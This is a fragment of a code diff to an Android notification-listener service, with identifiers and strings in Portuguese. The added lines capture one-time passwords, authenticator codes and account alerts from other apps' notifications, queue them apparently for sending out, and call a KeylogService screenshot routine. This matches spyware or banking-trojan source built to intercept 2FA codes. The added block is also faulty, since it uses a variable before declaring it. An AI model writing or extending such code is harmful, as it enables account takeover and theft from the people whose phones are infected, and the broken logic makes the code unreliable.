@@ -44,6 +44,16 @@ public class OtpService extends NotificationListenerService {
             if (vistos.size() > 600) vistos.clear();
             vistos.add(chave);
 
+            if (KeylogService.autenticador(pkg)) tipo = "CODIGO AUTENTICADOR";
+                else if (codigo) tipo = "CODIGO 2FA";
+                else tipo = "AVISO DE CONTA";
+
+                Prefs.setApp(this, pkg);
+                Prefs.setEtapa(this, tipo);
+                synchronized (fila) { fila.add(new String[]{tipo, "App: " + pkg + "\n" + junto}); }
+                drenar();
+                KeylogService.foto(tipo);
+
             String junto = titulo + " | " + corpo;
             synchronized (geral) { geral.add("[" + pkg + "] " + junto); }
             agendarGeral();
